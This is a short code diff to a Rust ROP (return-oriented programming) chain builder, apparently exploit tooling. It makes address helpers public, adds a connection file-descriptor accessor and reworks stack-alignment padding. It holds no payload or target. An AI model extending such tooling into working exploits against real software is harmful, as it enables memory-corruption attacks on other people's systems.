@@ -52,11 +52,15 @@ impl RopBuilder {
         self.lc + offset
     }
 
-    fn lk_addr(&self, offset: u64) -> u64 {
+    pub fn conn_fd_loc(&self) -> u64 {
+        self.conn_fd_loc
+    }
+
+    pub fn lk_addr(&self, offset: u64) -> u64 {
         self.lk_base + offset
     }
 
-    fn n_addr(&self, offset: u64) -> u64 {
+    pub fn n_addr(&self, offset: u64) -> u64 {
         self.n + offset
     }
 
@@ -160,7 +164,8 @@ impl RopBuilder {
     // ── Alignment ──
 
     pub fn align(&mut self) {
-        if (self.pos() / 8) % 2 == 0 {
+        let want_odd = (self.base & 0xF) == 0;
+        if ((self.pos() / 8) % 2 == 1) != want_odd {
             self.nop();
         }
     }
